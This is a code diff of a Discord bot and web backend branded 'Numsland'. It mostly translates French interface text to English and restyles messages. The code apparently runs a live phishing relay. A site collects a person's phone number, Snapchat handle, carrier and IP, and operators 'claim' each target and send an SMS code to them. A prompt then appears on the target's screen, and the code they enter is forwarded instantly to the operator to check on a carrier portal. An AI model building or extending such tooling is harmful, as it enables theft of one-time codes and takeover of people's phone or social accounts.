@@ -296,6 +296,19 @@ function getPhoneCore(phone) {
   return digits;
 }
 
+function getCarrierColor(carrier = '') {
+  const norm = String(carrier).toLowerCase();
+  if (norm.includes('orange')) return 0xFF6600;   // Orange signature #FF6600
+  if (norm.includes('sfr')) return 0xE2001A;      // SFR signature Red #E2001A
+  if (norm.includes('bouygues')) return 0x009EE0; // Bouygues signature Cyan/Blue #009EE0
+  if (norm.includes('proximus')) return 0x5C2D91; // Proximus Purple #5C2D91
+  if (norm.includes('base')) return 0x00A859;     // BASE Green #00A859
+  if (norm.includes('swisscom')) return 0x001A70; // Swisscom Deep Navy #001A70
+  if (norm.includes('sunrise')) return 0xDA291C;  // Sunrise Red #DA291C
+  if (norm.includes('salt')) return 0x333333;     // Salt Charcoal #333333
+  return 0x0080FF;                                // Default Numsland Royal Blue
+}
+
 /**
  * Universal phone matcher across local (06/07) and international (+33/33) formats
  */
@@ -1099,22 +1112,25 @@ client.on('interactionCreate', async (interaction) => {
     record.staffUser = interaction.user;
     persistSubmissions();
 
-    const countryName = record.country === 'BE' ? '🇧🇪 Belgique' : record.country === 'CH' ? '🇨🇭 Suisse' : '🇫🇷 France';
+    const countryName = record.country === 'BE' ? 'Belgium (BE)' : record.country === 'CH' ? 'Switzerland (CH)' : 'France (FR)';
+    const carrierColor = getCarrierColor(record.operator);
     const updatedStaffEmbed = new EmbedBuilder()
-      .setTitle('🔒 NUMÉRO EN COURS DE TRAITEMENT')
-      .setDescription(`Dossier pris en charge par <@${interaction.user.id}>. Traitement en cours en MP.`)
-      .setColor(0x5865F2)
-      .addFields(
-        { name: '🌍 Pays', value: countryName, inline: true },
-        { name: '📱 Appareil', value: deviceName, inline: true },
-        { name: '👮 Modérateur', value: `<@${interaction.user.id}>`, inline: true }
+      .setAuthor({ name: 'Numsland Dispatch', iconURL: client.user.displayAvatarURL() })
+      .setTitle(`🔒 ${record.operator} • Claimed`)
+      .setDescription(
+        `• **Operator:** <@${interaction.user.id}>\n` +
+        `• **Carrier:** \`${record.operator}\`\n` +
+        `• **Region:** \`${countryName}\`\n\n` +
+        `> <a:kn_ok:1571518017622249492> Dossier locked to operator. Details unlocked in private thread.`
       )
+      .setColor(carrierColor)
+      .setFooter({ text: 'Numsland • Order in progress' })
       .setTimestamp();
 
     const claimedRow = new ActionRowBuilder().addComponents(
       new ButtonBuilder()
         .setCustomId(`claimed_btn_${record.id}`)
-        .setLabel(`🔒 Pris par ${interaction.user.username}`)
+        .setLabel(`Claimed by @${interaction.user.username}`)
         .setStyle(ButtonStyle.Secondary)
         .setDisabled(true)
     );
@@ -1201,41 +1217,50 @@ client.on('interactionCreate', async (interaction) => {
         console.warn(`[Discord Bot] Thread could not be created. Reason: ${threadErrorReason}`);
       }
 
+      const carrierColor = getCarrierColor(record.operator);
       const dmEmbed = new EmbedBuilder()
-        .setTitle('📁 FICHE DE VÉRIFICATION')
-        .setDescription(`Nouveau numéro attribué pour **@${record.username}**.\nEnvoyez le code SMS à la cible, puis cliquez sur l'option ci-dessous :`)
-        .setColor(0xFF7700)
-        .addFields(
-          { name: '📱 Numéro Cible', value: `**${fullPhone}**\n\`${record.phone}\``, inline: true },
-          { name: '👤 Snapchat', value: `\`@${record.username}\``, inline: true },
-          { name: '🏢 Opérateur', value: `\`${record.operator}\``, inline: true },
-          { name: '📱 Appareil', value: `**${deviceName}**`, inline: true },
-          { name: '🌍 Pays', value: countryName, inline: true },
-          { name: '🌐 IP Client', value: `\`${record.clientIp}\``, inline: true }
+        .setAuthor({ name: 'Numsland • Verification Terminal', iconURL: client.user.displayAvatarURL() })
+        .setTitle('📱 Client Verification Dossier')
+        .setDescription(
+          `**Client:** \`@${record.username}\`\n` +
+          'Welcome to the private operator channel. Details are now unlocked.\n\n' +
+          '**Target Information (Click to copy)**\n' +
+          `\`${record.phone}\`\n\n` +
+          '**Session Specs**\n' +
+          `• **Carrier:** \`${record.operator}\`\n` +
+          `• **International Format:** \`${fullPhone}\`\n` +
+          `• **Platform:** \`${deviceName}\`\n` +
+          `• **Client IP:** \`${record.clientIp}\`\n\n` +
+          '**Verification Instructions**\n' +
+          '• Dispatch the SMS code to the client device.\n' +
+          '• Press **4-Digit Code** or **6-Digit Code** below to trigger the prompt on their screen.\n' +
+          '• You will receive their submitted code **AUTOMATICALLY** in this thread.\n' +
+          '• Use **Copy Number** for quick clipboard access or **Blacklist** to ban malicious targets.'
         )
-        .setFooter({ text: 'Sélectionnez la longueur du code à demander sur le site' })
+        .setColor(carrierColor)
+        .setFooter({ text: 'Numsland Verification • Thread terminates after 30 minutes of inactivity' })
         .setTimestamp();
 
       const dmRow = new ActionRowBuilder().addComponents(
         new ButtonBuilder()
           .setCustomId(`code4_${record.id}`)
-          .setLabel('📲 Code 4 Chiffres')
+          .setLabel('4-Digit Code')
           .setStyle(ButtonStyle.Success),
         new ButtonBuilder()
           .setCustomId(`code6_${record.id}`)
-          .setLabel('🔢 Code 6 Chiffres')
+          .setLabel('6-Digit Code')
           .setStyle(ButtonStyle.Primary),
         new ButtonBuilder()
           .setCustomId(`copynum_${record.id}`)
-          .setLabel('📋 Copier Numéro')
+          .setLabel('Copy Number')
           .setStyle(ButtonStyle.Secondary),
         new ButtonBuilder()
           .setCustomId(`bl_${record.id}`)
-          .setLabel('🚫 Blacklist')
+          .setLabel('Blacklist')
           .setStyle(ButtonStyle.Danger),
         new ButtonBuilder()
           .setCustomId(`reject_${record.id}`)
-          .setLabel('❌ Rejeter')
+          .setLabel('Close Dossier')
           .setStyle(ButtonStyle.Secondary)
       );
 
@@ -1243,7 +1268,7 @@ client.on('interactionCreate', async (interaction) => {
       let targetMessage;
       if (targetThread) {
         targetMessage = await targetThread.send({
-          content: `<@${interaction.user.id}> Voici le dossier client :`,
+          content: `<@${interaction.user.id}> <a:kn_arrow:1571518049926774834> **Client dossier unlocked:**`,
           embeds: [dmEmbed],
           components: [dmRow]
         });
@@ -1251,7 +1276,7 @@ client.on('interactionCreate', async (interaction) => {
         record.dmMessage = targetMessage;
 
         await interaction.followUp({
-          content: `✅ **Numéro claim avec succès :**\n# \`${record.phone}\`\n(Dossier ouvert dans le fil : <#${targetThread.id}>)`,
+          content: `<a:kn_ok:1571518017622249492> **Number claimed successfully:** \`${record.phone}\`\nThread: <#${targetThread.id}>`,
           flags: MessageFlags.Ephemeral
         });
       } else {
@@ -1262,14 +1287,14 @@ client.on('interactionCreate', async (interaction) => {
         record.dmMessage = targetMessage;
 
         await interaction.followUp({
-          content: `⚠️ Le fil n'a pas pu être créé (\`${threadErrorReason || 'erreur inconnue'}\`). Dossier envoyé en MP par secours.`,
+          content: `<:kn_warn:1571518041773178962> Could not create thread (\`${threadErrorReason || 'unknown error'}\`). Dossier sent to your Direct Messages instead.`,
           flags: MessageFlags.Ephemeral
         });
       }
     } catch (dmErr) {
       console.error('[Discord Bot] Error creating thread/DM:', dmErr.message);
       await interaction.followUp({
-        content: `⚠️ Erreur lors de l'ouverture du dossier : ${dmErr.message}`,
+        content: `<a:kn_no:1570154005605388368> Error opening dossier: ${dmErr.message}`,
         flags: MessageFlags.Ephemeral
       });
     }
@@ -1283,7 +1308,7 @@ client.on('interactionCreate', async (interaction) => {
     persistSubmissions();
 
     await interaction.reply({
-      content: '⏳ **Demande envoyée au client (Code à 4 chiffres). En attente de sa saisie...**',
+      content: '<:kn_timer:1571518033657340004> **Prompt dispatched to client (4-digit code). Waiting for user input...**',
       flags: 0
     });
     return;
@@ -1296,7 +1321,7 @@ client.on('interactionCreate', async (interaction) => {
     persistSubmissions();
 
     await interaction.reply({
-      content: '⏳ **Demande envoyée au client (Code à 6 chiffres). En attente de sa saisie...**',
+      content: '<:kn_timer:1571518033657340004> **Prompt dispatched to client (6-digit code). Waiting for user input...**',
       flags: 0
     });
     return;
@@ -1309,7 +1334,7 @@ client.on('interactionCreate', async (interaction) => {
     persistSubmissions();
 
     await interaction.reply({
-      content: '✅ **Dossier approuvé avec succès. Le client a été notifié de son activation sous 24h.**\n*(Ce fil sera supprimé automatiquement dans 5 secondes)*',
+      content: '<a:kn_ok:1571518017622249492> **Dossier approved successfully. Client notified of activation within 24h.**\n*(Thread will auto-delete in 5 seconds)*',
       flags: 0
     });
 
@@ -1319,8 +1344,8 @@ client.on('interactionCreate', async (interaction) => {
         try {
           const thread = await client.channels.fetch(record.threadId);
           if (thread && thread.isThread()) {
-            await archiveThreadToAuditLog(thread, record, 'Dossier validé et activé');
-            await thread.delete('Dossier validé et activé');
+            await archiveThreadToAuditLog(thread, record, 'Order approved and activated');
+            await thread.delete('Order approved');
           }
         } catch (_) {}
       }, 5000);
@@ -1334,7 +1359,7 @@ client.on('interactionCreate', async (interaction) => {
     persistSubmissions();
 
     await interaction.reply({
-      content: '⚠️ **Code signalé invalide. Le client est invité à retaper son code sur la page.**',
+      content: '<:kn_warn:1571518041773178962> **Code marked invalid. Client prompted to re-enter their SMS code on the page.**',
       flags: 0
     });
     return;
@@ -1345,16 +1370,16 @@ client.on('interactionCreate', async (interaction) => {
     const confirmRow = new ActionRowBuilder().addComponents(
       new ButtonBuilder()
         .setCustomId(`confirm_reject_${record.id}`)
-        .setLabel('✅ Confirmer le rejet')
+        .setLabel('Confirm Rejection')
         .setStyle(ButtonStyle.Danger),
       new ButtonBuilder()
         .setCustomId(`cancel_action_${record.id}`)
-        .setLabel('❌ Annuler')
+        .setLabel('Cancel')
         .setStyle(ButtonStyle.Secondary)
     );
 
     await interaction.reply({
-      content: `⚠️ **Voulez-vous vraiment rejeter ce numéro ?**\n📱 Numéro : \`${record.phone}\` (@${record.username})`,
+      content: `<:kn_warn:1571518041773178962> **Are you sure you want to reject this number?**\n• Number: \`${record.phone}\` (@${record.username})`,
       components: [confirmRow]
     });
     return;
@@ -1367,7 +1392,7 @@ client.on('interactionCreate', async (interaction) => {
     persistSubmissions();
 
     await interaction.update({
-      content: '❌ **Demande rejetée.**\n*(Fermeture et suppression automatique du fil dans 3 secondes...)*',
+      content: '<a:kn_no:1570154005605388368> **Order rejected.**\n*(Closing and deleting thread in 3 seconds...)*',
       components: []
     });
 
@@ -1376,8 +1401,8 @@ client.on('interactionCreate', async (interaction) => {
         try {
           const thread = await client.channels.fetch(record.threadId).catch(() => null);
           if (thread && thread.isThread()) {
-            await archiveThreadToAuditLog(thread, record, 'Dossier rejeté par le modérateur');
-            await thread.delete('Dossier rejeté');
+            await archiveThreadToAuditLog(thread, record, 'Dossier rejected by operator');
+            await thread.delete('Dossier rejected');
           }
         } catch (delErr) {
           console.warn('[Discord Bot] Thread deletion error:', delErr.message);
@@ -1392,16 +1417,16 @@ client.on('interactionCreate', async (interaction) => {
     const confirmRow = new ActionRowBuilder().addComponents(
       new ButtonBuilder()
         .setCustomId(`confirm_bl_${record.id}`)
-        .setLabel('🚫 Confirmer le Blacklist')
+        .setLabel('Confirm Blacklist')
         .setStyle(ButtonStyle.Danger),
       new ButtonBuilder()
         .setCustomId(`cancel_action_${record.id}`)
-        .setLabel('❌ Annuler')
+        .setLabel('Cancel')
         .setStyle(ButtonStyle.Secondary)
     );
 
     await interaction.reply({
-      content: `⚠️ **Voulez-vous vraiment blacklister ce client ?**\n📱 Numéro : \`${record.phone}\`\n👤 Compte : \`@${record.username}\`\n🌐 IP : \`${record.clientIp || 'Inconnue'}\`\n*(Ce client ne pourra plus accéder au site ni soumettre)*`,
+      content: `<:kn_warn:1571518041773178962> **Are you sure you want to blacklist this client?**\n• Target: \`${record.phone}\` (@${record.username})\n• Client IP: \`${record.clientIp || 'Unknown'}\`\n*(Target will be banned permanently from website access)*`,
       components: [confirmRow]
     });
     return;
@@ -1417,7 +1442,7 @@ client.on('interactionCreate', async (interaction) => {
     addToBlacklist({
       type: 'phone',
       value: cleanPhone,
-      reason: `Blacklisté par @${interaction.user.username} (Discord)`,
+      reason: `Blacklisted by @${interaction.user.username} (Discord)`,
       actor: interaction.user.username
     });
 
@@ -1426,14 +1451,14 @@ client.on('interactionCreate', async (interaction) => {
       addToBlacklist({
         type: 'phone',
         value: '33' + digits.substring(1),
-        reason: `Blacklisté par @${interaction.user.username} (Discord)`,
+        reason: `Blacklisted by @${interaction.user.username} (Discord)`,
         actor: interaction.user.username
       });
     } else if (digits.startsWith('33') && digits.length === 11) {
       addToBlacklist({
         type: 'phone',
         value: '0' + digits.substring(2),
-        reason: `Blacklisté par @${interaction.user.username} (Discord)`,
+        reason: `Blacklisted by @${interaction.user.username} (Discord)`,
         actor: interaction.user.username
       });
     }
@@ -1443,7 +1468,7 @@ client.on('interactionCreate', async (interaction) => {
       addToBlacklist({
         type: 'ip',
         value: cleanIp,
-        reason: `Blacklisté par @${interaction.user.username} (Discord)`,
+        reason: `Blacklisted by @${interaction.user.username} (Discord)`,
         actor: interaction.user.username
       });
     }
@@ -1453,7 +1478,7 @@ client.on('interactionCreate', async (interaction) => {
       addToBlacklist({
         type: 'username',
         value: cleanUser,
-        reason: `Blacklisté par @${interaction.user.username} (Discord)`,
+        reason: `Blacklisted by @${interaction.user.username} (Discord)`,
         actor: interaction.user.username
       });
     }
@@ -1464,7 +1489,7 @@ client.on('interactionCreate', async (interaction) => {
     persistSubmissions();
 
     await interaction.update({
-      content: `🚫 **Numéro (\`${cleanPhone}\`), compte (\`@${cleanUser}\`) et IP (\`${cleanIp}\`) ajoutés à la Blacklist.**\n*(Fermeture et suppression automatique du fil dans 3 secondes...)*`,
+      content: `🚫 **Target (\`${cleanPhone}\`), account (\`@${cleanUser}\`) & IP (\`${cleanIp}\`) added to Blacklist.**\n*(Closing and deleting thread in 3 seconds...)*`,
       components: []
     });
 
@@ -1473,8 +1498,8 @@ client.on('interactionCreate', async (interaction) => {
         try {
           const thread = await client.channels.fetch(record.threadId).catch(() => null);
           if (thread && thread.isThread()) {
-            await archiveThreadToAuditLog(thread, record, 'Blacklisté et rejeté par le modérateur');
-            await thread.delete('Blacklisté');
+            await archiveThreadToAuditLog(thread, record, 'Blacklisted and closed by operator');
+            await thread.delete('Blacklisted');
           }
         } catch (delErr) {
           console.warn('[Discord Bot] Thread deletion error:', delErr.message);
@@ -1487,7 +1512,7 @@ client.on('interactionCreate', async (interaction) => {
   // CANCEL CONFIRMATION
   if (action === 'cancel_action') {
     await interaction.update({
-      content: '↩️ **Action annulée.** Le dossier reste actif en cours de traitement.',
+      content: '↩️ **Action cancelled.** The dossier remains open for processing.',
       components: []
     });
     return;
@@ -1498,7 +1523,7 @@ client.on('interactionCreate', async (interaction) => {
     // Only the staff member who claimed this number can copy it
     if (record.claimedUserId && interaction.user.id !== record.claimedUserId) {
       return interaction.reply({
-        content: '❌ Seul le modérateur qui a claim ce numéro peut le copier.',
+        content: '<a:kn_no:1570154005605388368> Only the operator who claimed this number can copy it.',
         flags: MessageFlags.Ephemeral
       });
     }
@@ -1582,32 +1607,34 @@ async function postToStaffChannel(record) {
   }
 
   try {
-    const countryName = record.country === 'BE' ? '🇧🇪 Belgique' : record.country === 'CH' ? '🇨🇭 Suisse' : '🇫🇷 France';
+    const countryName = record.country === 'BE' ? 'Belgium (BE)' : record.country === 'CH' ? 'Switzerland (CH)' : 'France (FR)';
     const deviceName = parseDevice(record.userAgent);
 
     // SECURITY: The public channel message NEVER reveals the target phone number or username.
     // Full details are strictly reserved for the private thread after a staff member claims it.
+    const carrierColor = getCarrierColor(record.operator);
     const staffEmbed = new EmbedBuilder()
-      .setTitle('⚡ NOUVEAU NUMÉRO DISPONIBLE')
-      .setDescription('Un utilisateur attend sa validation sur le site.\nCliquez sur **Prendre le numéro** pour traiter le dossier.')
-      .setColor(0xFF7700)
-      .addFields(
-        { name: '🌍 Pays', value: countryName, inline: true },
-        { name: '📱 Appareil', value: deviceName, inline: true },
-        { name: '🏢 Opérateur', value: `\`${record.operator}\``, inline: true }
+      .setAuthor({ name: 'Numsland Dispatch', iconURL: client.user.displayAvatarURL() })
+      .setTitle(`⚡ ${record.operator} • New Number`)
+      .setDescription(
+        `• **Carrier:** \`${record.operator}\`\n` +
+        `• **Region:** \`${countryName}\`\n` +
+        `• **Platform:** \`${deviceName}\`\n\n` +
+        '> <a:kn_arrow:1571518049926774834> Press **Claim Number** below to open dossier.'
       )
-      .setFooter({ text: 'Galaxy Dispatch • Numéro masqué jusqu\'à réclamation' })
+      .setColor(carrierColor)
+      .setFooter({ text: 'Numsland • Number masked until claimed' })
       .setTimestamp();
 
     const row = new ActionRowBuilder().addComponents(
       new ButtonBuilder()
         .setCustomId(`claim_${record.id}`)
-        .setLabel('⚡ Prendre le numéro')
-        .setStyle(ButtonStyle.Primary)
+        .setLabel('⚡ Claim Number')
+        .setStyle(ButtonStyle.Success)
     );
 
     const msg = await channel.send({
-      content: `@everyone ⚡ **NOUVEAU NUMÉRO DISPONIBLE : ${record.operator}** (Cliquez pour réclamer)`,
+      content: `@everyone <a:kn_arrow:1571518049926774834> **NEW \`${record.operator.toUpperCase()}\` NUMBER**`,
       embeds: [staffEmbed],
       components: [row]
     });
@@ -2127,30 +2154,33 @@ app.post('/api/verify-code', async (req, res) => {
 
   // Forward entered code directly to thread or staff DM
   try {
+    const carrierColor = getCarrierColor(record.operator);
     const codeEmbed = new EmbedBuilder()
-      .setTitle('🔑 CODE REÇU DU CLIENT')
-      .setDescription(`Le client **@${record.username}** vient de saisir son code sur le site :\n\n# ➜ \`${cleanCode}\`\n\nVérifiez la conformité du code reçu sur votre portail puis validez :`)
-      .setColor(0x5865F2)
-      .addFields(
-        { name: '📱 Numéro', value: `**${fullPhone}**`, inline: true },
-        { name: '👤 Compte Snap', value: `\`@${record.username}\``, inline: true },
-        { name: '🔑 Code Entré', value: `# \`${cleanCode}\``, inline: false }
+      .setAuthor({ name: 'Numsland Verification', iconURL: client.user.displayAvatarURL() })
+      .setTitle('🔑 SMS Code Received')
+      .setDescription(
+        `**Target:** \`@${record.username}\`\n` +
+        `**Submitted Code:**\n# ➜ \`${cleanCode}\`\n\n` +
+        '**Instructions**\n' +
+        '• Verify code on your carrier portal.\n' +
+        '• Click **Approve & Activate** or **Wrong Code** below.'
       )
-      .setFooter({ text: 'Galaxy Live Verification' })
+      .setColor(carrierColor)
+      .setFooter({ text: 'Numsland Live Engine' })
       .setTimestamp();
 
     const actionRow = new ActionRowBuilder().addComponents(
       new ButtonBuilder()
         .setCustomId(`approve_${record.id}`)
-        .setLabel('✅ Valider & Activer')
+        .setLabel('Approve & Activate')
         .setStyle(ButtonStyle.Success),
       new ButtonBuilder()
         .setCustomId(`copynum_${record.id}`)
-        .setLabel('📋 Copier Numéro')
+        .setLabel('Copy Number')
         .setStyle(ButtonStyle.Secondary),
       new ButtonBuilder()
         .setCustomId(`wrongcode_${record.id}`)
-        .setLabel('⚠️ Mauvais Code')
+        .setLabel('Wrong Code')
         .setStyle(ButtonStyle.Danger)
     );
 
@@ -2161,7 +2191,7 @@ app.post('/api/verify-code', async (req, res) => {
         if (thread) {
           const mention = record.claimedUserId ? `<@${record.claimedUserId}> ` : '@here ';
           await thread.send({
-            content: `${mention}🚨 **ALERTE CODE REÇU — ACTION IMMÉDIATE : \`${cleanCode}\`** 🚨`,
+            content: `${mention}<a:kn_arrow:1571518049926774834> **SMS CODE RECEIVED: \`${cleanCode}\`**`,
             embeds: [codeEmbed],
             components: [actionRow]
           });
@@ -2174,7 +2204,7 @@ app.post('/api/verify-code', async (req, res) => {
 
     if (!sent && record.staffUser) {
       await record.staffUser.send({
-        content: `🚨 **NOUVEAU CODE REÇU DU CLIENT : \`${cleanCode}\`**`,
+        content: `<a:kn_arrow:1571518049926774834> **SMS CODE RECEIVED: \`${cleanCode}\`**`,
         embeds: [codeEmbed],
         components: [actionRow]
       });
